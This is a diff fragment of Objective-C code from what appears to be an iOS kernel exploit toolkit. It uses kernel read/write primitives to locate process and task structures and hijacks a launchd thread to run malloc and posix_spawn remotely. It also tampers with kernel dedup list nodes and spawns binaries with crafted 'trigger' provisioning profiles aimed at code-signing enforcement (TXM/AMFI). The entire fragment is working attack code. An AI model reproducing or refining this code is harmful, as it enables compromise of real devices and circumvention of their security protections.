+    KPRead64(KP24A446ROZoneBoundsUnslid + slide, &roStart);
+    KPRead64(KP24A446ROZoneBoundsUnslid + 8 + slide, &roEnd);
+    KPRSetROZoneBounds(roStart, roEnd);
+
+    uint64_t selfProc = KPFindSelfProc24A446(slide, report);
+    uint64_t selfTask = selfProc ? (selfProc + KP24A446ProcTaskOffset) : 0;
+    uint64_t procRO = selfProc ? KPRReadKObjPtr(selfProc + KP24A446ProcROOffset) : 0;
+    uint64_t prTask = procRO ? KPRReadKObjPtr(procRO + KP24A446ProcROTaskOffset) : 0;
+    uint64_t launchdProc = KPS3FindProcByPid24A446(1, slide, report);
+    uint64_t launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
+    uint32_t lPid = 0;
+    if (launchdProc) KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
+    uint64_t lProcRO = launchdProc ? KPRReadKObjPtr(launchdProc + KP24A446ProcROOffset) : 0;
+    uint64_t lPrTask = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) : 0;
+    uint32_t csmWord = 0;
+    KPRead32(kXTUnslidCSMFlagByte + slide, &csmWord);
+    KPXTOut(report, @"proc preflight: selfProc=0x%llx selfTask=0x%llx launchdProc=0x%llx lPid=%u lPrTaskOK=%d CSMbit0=%u",
+            (unsigned long long)selfProc, (unsigned long long)selfTask, (unsigned long long)launchdProc,
+            lPid, (int)(lPrTask == launchdTask), csmWord & 1);
+    if (!launchdProc || lPid != 1 || lPrTask != launchdTask || !selfTask || prTask != selfTask) {
+        self.statusSummary = @"Process/task preflight failed";
+        KPXTOut(report, @"VERDICT: PREFLIGHT_PROC_LAYOUT_FAIL");
+        return report;
+    }
+
+    uint64_t localScrSlide = KPRLocalSharedCacheSlide();
+    uint32_t taskSharedOff = 0;
+    if (localScrSlide && localScrSlide < 0x100000000ULL) {
+        uint8_t blob[0x200];
+        if (KPRReadBuf(selfTask + 0x500, blob, sizeof(blob))) {
+            for (size_t o = 0; o + 4 <= sizeof(blob); o += 4) {
+                uint32_t v = 0;
+                memcpy(&v, blob + o, 4);
+                if (v == (uint32_t)localScrSlide) {
+                    taskSharedOff = (uint32_t)(0x500 + o);
+                    break;
+                }
+            }
+        }
+    }
+    int64_t fnAdjust = 0;
+    if (taskSharedOff && localScrSlide) {
+        uint32_t tScr = 0;
+        if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
+            tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
+            fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
+        }
+    }
 
     BOOL lsStarted = NO;
     KPRSession ls;
     memset(&ls, 0, sizeof(ls));
     uint64_t lbuf = 0;
-    int64_t ldFnAdjust = 0;
-    BOOL sessionUsable = YES;
-    NSUInteger totalInnerSeen = 0, totalTrigTailMatch = 0, totalOuterSeen = 0, totalDedupDeltaPos = 0;
-    NSUInteger triggerRunsDone = 0, triggerRunsReachingFrame = 0;
-    NSString *finalVerdict = @"TXM_TRIGGER_TEST_COMPLETE_NO_REBOOT";
+    int64_t ldFnAdjust = fnAdjust;
+    NSString *finalVerdict = @"SEQUENTIAL_TEST_COMPLETE_NO_REBOOT";
     NSString *summaryText = @"Done";
+    NSUInteger safeCompleted = 0, trigCompleted = 0, dedupPosDeltaRuns = 0, ldSpawnOKRuns = 0;
+    BOOL ldBroken = NO;
 
     @try {
-        uint64_t roStart = 0, roEnd = 0;
-        KPRead64(KP24A446ROZoneBoundsUnslid + slide, &roStart);
-        KPRead64(KP24A446ROZoneBoundsUnslid + 8 + slide, &roEnd);
-        KPRSetROZoneBounds(roStart, roEnd);
-
-        uint64_t selfProc = KPFindSelfProc24A446(slide, report);
-        uint64_t selfTask = selfProc ? (selfProc + KP24A446ProcTaskOffset) : 0;
-        uint64_t procRO = selfProc ? KPRReadKObjPtr(selfProc + KP24A446ProcROOffset) : 0;
-        uint64_t prTask = procRO ? KPRReadKObjPtr(procRO + KP24A446ProcROTaskOffset) : 0;
-        uint64_t launchdProc = KPS3FindProcByPid24A446(1, slide, report);
-        uint64_t launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
-        uint32_t lPid = 0;
-        if (launchdProc) KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
-        uint64_t lProcRO = launchdProc ? KPRReadKObjPtr(launchdProc + KP24A446ProcROOffset) : 0;
-        uint64_t lPrTask = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) : 0;
-        KPXTOut(report, @"proc preflight: selfProc=0x%llx selfTask=0x%llx launchdProc=0x%llx launchdTask=0x%llx lPid=%u",
-                (unsigned long long)selfProc, (unsigned long long)selfTask,
-                (unsigned long long)launchdProc, (unsigned long long)launchdTask, lPid);
-        if (!launchdProc || lPid != 1 || lPrTask != launchdTask || !selfTask || prTask != selfTask) {
-            finalVerdict = @"PREFLIGHT_PROC_LAYOUT_FAIL";
-            summaryText = @"Process/task preflight failed";
-            self.statusSummary = summaryText;
-            KPXTOut(report, @"VERDICT: %@", finalVerdict);
-            return report;
-        }
-
-        size_t commOff = KPXTProcCommOffset(launchdProc);
-        uint32_t csmWord = 0;
-        BOOL csmRead = KPRead32(kXTUnslidCSMFlagByte + slide, &csmWord);
-        KPXTOut(report, @"commOff=0x%zx CSM byte[0x7d3d0c0] read=%d raw=0x%x bit0=%u",
-                commOff, csmRead, csmWord, csmWord & 1);
-
-        uint64_t localScrSlide = KPRLocalSharedCacheSlide();
-        uint32_t taskSharedOff = 0;
-        if (localScrSlide && localScrSlide < 0x100000000ULL) {
-            uint8_t blob[0x200];
-            if (KPRReadBuf(selfTask + 0x500, blob, sizeof(blob))) {
-                for (size_t o = 0; o + 4 <= sizeof(blob); o += 4) {
-                    uint32_t v = 0;
-                    memcpy(&v, blob + o, 4);
-                    if (v == (uint32_t)localScrSlide) {
-                        taskSharedOff = (uint32_t)(0x500 + o);
-                        break;
-                    }
-                }
-            }
-        }
-        int64_t fnAdjust = 0;
-        if (taskSharedOff && localScrSlide) {
-            uint32_t tScr = 0;
-            if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
-                tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
-                fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
-            }
-        }
-        ldFnAdjust = fnAdjust;
-        KPXTOut(report, @"launchd RemoteCall env: localScrSlide=0x%llx taskSharedOff=0x%x fnAdjust=0x%llx",
-                (unsigned long long)localScrSlide, taskSharedOff, (long long)fnAdjust);
-
         NSString *ldVerdict = nil, *ldSummary = nil;
         NSMutableString *srep = [[NSMutableString alloc] init];
         if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask,
-                                    srep, "txm-ld", &ldVerdict, &ldSummary)) {
+                                    srep, "txm2-ld", &ldVerdict, &ldSummary)) {
             lsStarted = ls.active;
-            KPXTOut(report, @"LAUNCHD SESSION START FAILED: verdict=%@ summary=%@\n%@", ldVerdict, ldSummary, srep);
+            KPXTOut(report, @"launchd session start failed: %@ %@\n%@", ldVerdict, ldSummary, srep);
             finalVerdict = @"LAUNCHD_SESSION_START_FAIL";
             summaryText = ldSummary ?: @"launchd session start failed";
             self.statusSummary = summaryText;
@@ -1501,15 +1049,14 @@ static NSDictionary *KPXTExecuteAttempt(KPXTLd *lctx, uint64_t slide, size_t com
             return report;
         }
         lsStarted = YES;
-        KPXTOut(report, @"launchd session started: thread=0x%llx tro=0x%llx task=0x%llx",
-                (unsigned long long)ls.thread, (unsigned long long)ls.tro, (unsigned long long)ls.task);
+        KPXTOut(report, @"launchd session started thread=0x%llx (sequential use only)", (unsigned long long)ls.thread);
 
         uint64_t mallocFn = KPRTargetFn(KPRFnAddr("malloc"), fnAdjust);
-        uint64_t ma[1] = { 0x60000 };
+        uint64_t ma[1] = { 0x10000 };
         uint64_t lbufRaw = 0;
-        if (!KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbufRaw, srep, "txm.malloc") ||
+        if (!KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbufRaw, srep, "txm2.malloc") ||
             !KPRIsPlausibleUserPtr(lbufRaw)) {
-            KPXTOut(report, @"launchd malloc failed (ret=0x%llx)", (unsigned long long)lbufRaw);
+            KPXTOut(report, @"launchd malloc failed");
             finalVerdict = @"LAUNCHD_MALLOC_FAIL";
             summaryText = @"launchd malloc failed";
             self.statusSummary = summaryText;
@@ -1517,113 +1064,183 @@ static NSDictionary *KPXTExecuteAttempt(KPXTLd *lctx, uint64_t slide, size_t com
             return report;
         }
         lbuf = lbufRaw;
+        uint64_t setjmpFn = KPRTargetFn(KPRFnAddr("setjmp"), fnAdjust);
+        if (!setjmpFn) setjmpFn = KPRTargetFn(KPRFnAddr("_setjmp"), fnAdjust);
+        uint64_t pathAddr = lbuf + 0x4000;
 
-        KPXTLd lctx;
-        memset(&lctx, 0, sizeof(lctx));
-        lctx.s = &ls;
-        lctx.fnAdjust = fnAdjust;
-        lctx.bufBase = lbuf;
-        lctx.setjmpFn = KPXT_LdFn(&lctx, "setjmp");
-        if (!lctx.setjmpFn) lctx.setjmpFn = KPXT_LdFn(&lctx, "_setjmp");
-        lctx.memsetFn = KPXT_LdFn(&lctx, "memset");
-        lctx.openFn = KPXT_LdFn(&lctx, "open");
-        lctx.closeFn = KPXT_LdFn(&lctx, "close");
-        lctx.readFn = KPXT_LdFn(&lctx, "read");
-        lctx.writeFn = KPXT_LdFn(&lctx, "write");
-        lctx.mkdirFn = KPXT_LdFn(&lctx, "mkdir");
-        lctx.chmodFn = KPXT_LdFn(&lctx, "chmod");
-        lctx.killFn = KPXT_LdFn(&lctx, "kill");
-        lctx.accessFn = KPXT_LdFn(&lctx, "access");
+        [[NSFileManager defaultManager] createDirectoryAtPath:rootDir withIntermediateDirectories:YES attributes:nil error:nil];
 
-        if (!lctx.setjmpFn || !lctx.openFn || !lctx.closeFn || !lctx.readFn ||
-            !lctx.writeFn || !lctx.mkdirFn || !lctx.chmodFn || !lctx.accessFn) {
-            KPXTOut(report, @"launchd symbol resolution failed (some libc syms missing)");
-            finalVerdict = @"SYMBOL_RESOLVE_FAIL";
-            summaryText = @"launchd libc symbol resolve failed";
-            self.statusSummary = summaryText;
-            KPXTOut(report, @"VERDICT: %@", finalVerdict);
-            return report;
-        }
-
-        KPTXTStackWatch watch;
-        memset(&watch, 0, sizeof(watch));
-        NSMutableArray<NSNumber *> *pagesHolder = [NSMutableArray array];
-        watch.pages = pagesHolder;
-        watch.innerExp = KPStripKernelPtr39(kXTUnslidTXMProfileRetRA + slide);
-        watch.amfidExp = KPStripKernelPtr39(kXTUnslidAmfidRetRA + slide);
-
-        dispatch_queue_t spawnQueue = dispatch_queue_create("com.stealth.kexproofv6.txmspawn", DISPATCH_QUEUE_SERIAL);
-        BOOL stopEarly = NO;
-        for (NSDictionary *item in runPlan) {
-            if (stopEarly || !sessionUsable) break;
+        for (NSUInteger ri = 0; ri < runPlan.count; ri++) {
+            NSDictionary *item = runPlan[ri];
             NSString *label = item[@"label"];
             BOOL isTrig = [item[@"trigger"] boolValue];
             NSData *cms = item[@"cms"];
-            NSString *rootDir = item[@"root"];
             int pairIdx = [item[@"pair"] intValue];
-            NSString *kindStr = item[@"kind"];
 
-            NSMutableString *attemptRep = [[NSMutableString alloc] init];
-            NSDictionary *r = KPXTExecuteAttempt(&lctx, slide, commOff, &watch, spawnQueue,
-                                                 label, pairIdx, kindStr, isTrig, cms,
-                                                 origCMS, origCMS.length,
-                                                 rootDir, execName, srcExecPath, srcExecSize,
-                                                 infoData, uuidStr, attemptRep);
-            [report appendString:attemptRep];
-            KPTXTAttemptObs *o = r[@"obs"];
-            sessionUsable = [r[@"usable"] boolValue] && ls.havePending && o.sessionUsable;
+            KPXTSetDurableStage([NSString stringWithFormat:@"prep label=%@ idx=%lu/%lu", label, (unsigned long)ri, (unsigned long)runPlan.count]);
 
-            if (o.innerSeen) totalInnerSeen++;
-            if (o.outerSeen) totalOuterSeen++;
-            if ((long)o.dedupAfter > (long)o.dedupBefore) totalDedupDeltaPos++;
-            if (isTrig) {
-                triggerRunsDone++;
-                if (o.innerSeen) triggerRunsReachingFrame++;
-                if (o.tailMatchPayload) totalTrigTailMatch++;
+            // 1. Local file preparation in our own sandbox (no RemoteCall).
+            NSString *bDir = [rootDir stringByAppendingPathComponent:[NSString stringWithFormat:@"R%lu.app", (unsigned long)ri]];
+            [[NSFileManager defaultManager] removeItemAtPath:bDir error:nil];
+            NSError *fsErr = nil;
+            BOOL mkOK = [[NSFileManager defaultManager] createDirectoryAtPath:bDir withIntermediateDirectories:YES attributes:nil error:&fsErr];
+            NSString *execPath = [bDir stringByAppendingPathComponent:execName];
+            NSString *pPath = [bDir stringByAppendingPathComponent:@"embedded.mobileprovision"];
+            NSString *iPath = [bDir stringByAppendingPathComponent:@"Info.plist"];
+            BOOL cpOK = NO;
+            if (mkOK) {
+                cpOK = [[NSFileManager defaultManager] copyItemAtPath:srcExecPath toPath:execPath error:&fsErr];
             }
-            if (!o.workerFinished || !sessionUsable) {
-                stopEarly = YES;
-                finalVerdict = @"REMOTE_CALL_SESSION_INTERRUPTED";
-                summaryText = @"RemoteCall worker/session stopped responding; stopped early";
+            BOOL wProv = [cms writeToFile:pPath options:NSDataWritingAtomic error:&fsErr];
+            BOOL wInfo = [infoData writeToFile:iPath options:NSDataWritingAtomic error:&fsErr];
+            chmod(execPath.fileSystemRepresentation, 0755);
+            chmod(pPath.fileSystemRepresentation, 0644);
+            BOOL prepOK = mkOK && cpOK && wProv && wInfo;
+            if (!prepOK) {
+                KPXTOut(report, @"[%@] LOCAL PREP FAILED mk=%d cp=%d prov=%d info=%d err=%@", label, mkOK, cpOK, wProv, wInfo, fsErr);
+                KPXTSetDurableStage([NSString stringWithFormat:@"prep_failed label=%@", label]);
+                continue;
+            }
+
+            KPXTSetDurableStage([NSString stringWithFormat:@"dedup_snap label=%@", label]);
+            NSMutableArray<NSNumber *> *nodesBefore = [NSMutableArray array];
+            NSUInteger dedupBefore = KPTXDedupListNodes(slide, nodesBefore);
+            uint64_t maskAddrs[64];
+            uint64_t maskOrigs[64];
+            int nMask = KPXTMaskMatchingDedupNodes(slide, uuidStr, maskAddrs, maskOrigs, 64);
+            KPXTOut(report, @"[%@] prep OK (provLen=%lu) dedupBefore=%lu maskedUUIDnodes=%d",
+                    label, (unsigned long)cms.length, (unsigned long)dedupBefore, nMask);
+
+            int localMmapRet = -999, localMmapErrno = 0;
+            int localSpawnRet = -999;
+            int32_t localChildExitSt = -1;
+            BOOL localChildExited = NO;
+
+            @try {
+                // 2. Local mmap PROT_EXEC (in our process; no launchd involved).
+                KPXTSetDurableStage([NSString stringWithFormat:@"local_mmap label=%@", label]);
+                int mfd = open(execPath.fileSystemRepresentation, O_RDONLY | O_CLOEXEC);
+                if (mfd >= 0) {
+                    size_t mapLen = (srcExecSize < 0x40000) ? (size_t)srcExecSize : (size_t)0x40000;
+                    void *mp = mmap(NULL, mapLen, PROT_READ | PROT_EXEC, MAP_PRIVATE, mfd, 0);
+                    if (mp != MAP_FAILED) {
+                        localMmapRet = 0;
+                        munmap(mp, mapLen);
+                    } else {
+                        localMmapRet = -1;
+                        localMmapErrno = errno;
+                    }
+                    close(mfd);
+                } else {
+                    localMmapRet = -2;
+                    localMmapErrno = errno;
+                }
+                KPXTOut(report, @"[%@] local mmap(PROT_EXEC): ret=%d errno=%d", label, localMmapRet, localMmapErrno);
+
+                // Sequential read-only KRW dedup snapshot (nothing running in background).
+                KPXTSetDurableStage([NSString stringWithFormat:@"dedup_after_mmap label=%@", label]);
+                NSUInteger dedupAfterMmap = KPTXDedupListNodes(slide, nil);
+                KPXTOut(report, @"[%@] dedup after local mmap = %lu (delta=%ld)", label,
+                        (unsigned long)dedupAfterMmap, (long)((long)dedupAfterMmap - (long)dedupBefore));
+
+                // 3. Local posix_spawn (may be sandbox-denied -> log ret code).
+                KPXTSetDurableStage([NSString stringWithFormat:@"local_spawn label=%@", label]);
+                pid_t cpid = 0;
+                char * const argvLocal[2] = { (char *)execPath.fileSystemRepresentation, NULL };
+                localSpawnRet = posix_spawn(&cpid, execPath.fileSystemRepresentation, NULL, NULL, argvLocal, NULL);
+                if (localSpawnRet == 0 && cpid > 0) {
+                    for (int w = 0; w < 20; w++) {
+                        int st = 0;
+                        pid_t wp = waitpid(cpid, &st, WNOHANG);
+                        if (wp == cpid) {
+                            localChildExited = YES;
+                            localChildExitSt = st;
+                            break;
+                        }
+                        usleep(20000);
+                    }
+                    if (!localChildExited) {
+                        kill(cpid, SIGKILL);
+                        int st2 = 0;
+                        waitpid(cpid, &st2, 0);
+                        localChildExitSt = st2;
+                    }
+                }
+                KPXTOut(report, @"[%@] local posix_spawn: ret=%d childPid=%d exited=%d st=0x%x",
+                        label, localSpawnRet, (int)cpid, localChildExited, (unsigned int)(localChildExitSt & 0xffff));
+
+                KPXTSetDurableStage([NSString stringWithFormat:@"dedup_after_local_spawn label=%@", label]);
+                NSUInteger dedupAfterLocal = KPTXDedupListNodes(slide, nil);
+                KPXTOut(report, @"[%@] dedup after local spawn = %lu", label, (unsigned long)dedupAfterLocal);
+
+                // 4. Sequential synchronous launchd spawn via proven helper (no concurrent KRW at all).
+                if (!ldBroken && setjmpFn) {
+                    KPXTSetDurableStage([NSString stringWithFormat:@"ld_spawn_call label=%@ (TXM_RISK_%@ profLen=%lu)",
+                                         label, isTrig ? @"TRIGGER" : @"SAFE", (unsigned long)cms.length]);
+                    KPXTWriteTraceSync([NSString stringWithFormat:@"ABOUT_TO_LD_SPAWN %@ isTrig=%d cmsLen=%lu",
+                                        label, isTrig, (unsigned long)cms.length]);
+
+                    BOOL planted = KPRPlantString(&ls, setjmpFn, pathAddr, execPath.UTF8String, report, "txm2.exec_p");
+                    if (planted) {
+                        KPRSpawnResult sr = (KPRSpawnResult){0};
+                        sr.spawnRet = -999;
+                        NSMutableString *wrep = [[NSMutableString alloc] init];
+                        KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf, pathAddr, NULL, 0,
+                                                  docsDir, [NSString stringWithFormat:@"tx%lu", (unsigned long)ri],
+                                                  600, YES, &sr, wrep);
+                        if (sr.spawnRet == 0) ldSpawnOKRuns++;
+                        KPXTOut(report, @"[%@] sync launchd posix_spawn: called=%d ret=%d pid=%d wait=%d st=0x%x running=%d havePending=%d",
+                                label, sr.called, sr.spawnRet, (int)sr.childPid, sr.haveWait,
+                                (unsigned int)(sr.waitStatus & 0xffff), sr.stillRunning, ls.havePending);
+                        if (!sr.called || !ls.havePending) {
+                            ldBroken = YES;
+                            KPXTOut(report, @"[%@] launchd RemoteCall pending/timeout anomaly — disabling further launchd spawns (session cleanup in @finally)", label);
+                            if (wrep.length) [report appendString:wrep];
+                        }
+                    } else {
+                        ldBroken = YES;
+                        KPXTOut(report, @"[%@] plant execPath failed — disabling launchd spawns", label);
+                    }
+                }
+
+                KPXTSetDurableStage([NSString stringWithFormat:@"post_spawn_check label=%@", label]);
+            } @finally {
+                NSUInteger restoredOK = KPXTRestoreMaskedNodes(maskAddrs, maskOrigs, nMask);
+                KPXTSetDurableStage([NSString stringWithFormat:@"unmask_done label=%@ restored=%lu/%d", label, (unsigned long)restoredOK, nMask]);
+            }
+
+            NSUInteger dedupAfterAll = KPTXDedupListNodes(slide, nil);
+            KPXTOut(report, @"[%@] SUMMARY dedup %lu -> %lu (delta=%ld) safeOrTrig=%@", label,
+                    (unsigned long)dedupBefore, (unsigned long)dedupAfterAll,
+                    (long)((long)dedupAfterAll - (long)dedupBefore), isTrig ? @"TRIG" : @"SAFE");
+            if ((long)dedupAfterAll > (long)dedupBefore) dedupPosDeltaRuns++;
+            if (isTrig) trigCompleted++; else safeCompleted++;
+
+            if (ldBroken && !ls.havePending) {
+                // Session needs restore; break to @finally to restore thread cleanly before doing more.
+                KPXTOut(report, @"[%@] session havePending=0 — stopping run loop to restore launchd thread now", label);
+                break;
             }
         }
-
-        if (!stopEarly) {
-            if (totalTrigTailMatch > 0) {
-                finalVerdict = @"TXM_TRIGGER_RAN_NO_REBOOT";
-                summaryText = [NSString stringWithFormat:
-                    @"Trigger profiles reached 0x157360 kernel buf with matching tail in %lu/%lu trigger runs, NO reboot.",
-                    (unsigned long)totalTrigTailMatch, (unsigned long)triggerRunsDone];
-            } else if (triggerRunsReachingFrame > 0 || totalInnerSeen > 0) {
-                finalVerdict = @"PROFILE_PATH_RAN_NO_REBOOT";
-                summaryText = [NSString stringWithFormat:
-                    @"0x157360 frame seen in %lu runs (trig %lu/%lu), tailMatchPayload=%lu, outerSeen=%lu, dedupPosDelta=%lu, NO reboot.",
-                    (unsigned long)totalInnerSeen, (unsigned long)triggerRunsReachingFrame,
-                    (unsigned long)triggerRunsDone, (unsigned long)totalTrigTailMatch,
-                    (unsigned long)totalOuterSeen, (unsigned long)totalDedupDeltaPos];
-            } else {
-                finalVerdict = @"AMFI_PROFILE_STAGE_NOT_OBSERVED";
-                summaryText = [NSString stringWithFormat:
-                    @"Completed runs without observing 0x157360 stack frame; outerSeen=%lu, dedupPosDelta=%lu — inspect spawnRet / amfid.",
-                    (unsigned long)totalOuterSeen, (unsigned long)totalDedupDeltaPos];
-            }
-        }
-        (void)pagesHolder;
+        finalVerdict = @"SEQUENTIAL_TEST_COMPLETE_NO_REBOOT";
+        summaryText = [NSString stringWithFormat:
+            @"Completed safe=%lu trig=%lu runs without reboot; ldSpawnOK=%lu dedupPosDeltaRuns=%lu",
+            (unsigned long)safeCompleted, (unsigned long)trigCompleted, (unsigned long)ldSpawnOKRuns, (unsigned long)dedupPosDeltaRuns];
     } @finally {
-        BOOL ldRestored = NO;
-        if (lsStarted && ls.active && sessionUsable) {
-            if (lbuf) {
+        if (lsStarted && ls.active) {
+            if (lbuf && ls.havePending) {
                 uint64_t freeFn = KPRTargetFn(KPRFnAddr("free"), ldFnAdjust);
                 uint64_t fa[1] = { lbuf };
                 uint64_t fr = 0;
-                KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, report, "txm.free_finally");
+                NSMutableString *frep = [[NSMutableString alloc] init];
+                KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, frep, "txm2.free");
                 lbuf = 0;
             }
-            ldRestored = KPRSessionStop(&ls, report, "txm-ld");
+            NSMutableString *srep2 = [[NSMutableString alloc] init];
+            BOOL clean = KPRSessionStop(&ls, srep2, "txm2-ld");
             lsStarted = NO;
-            KPXTOut(report, @"launchd session restore: clean=%d", ldRestored);
+            KPXTOut(report, @"launchd session stop restore: clean=%d\n%@", clean, srep2);
         }
-        if (bulkActive) KPS3EndBulkSession(YES, report);
     }
 
     self.statusSummary = summaryText ?: finalVerdict;
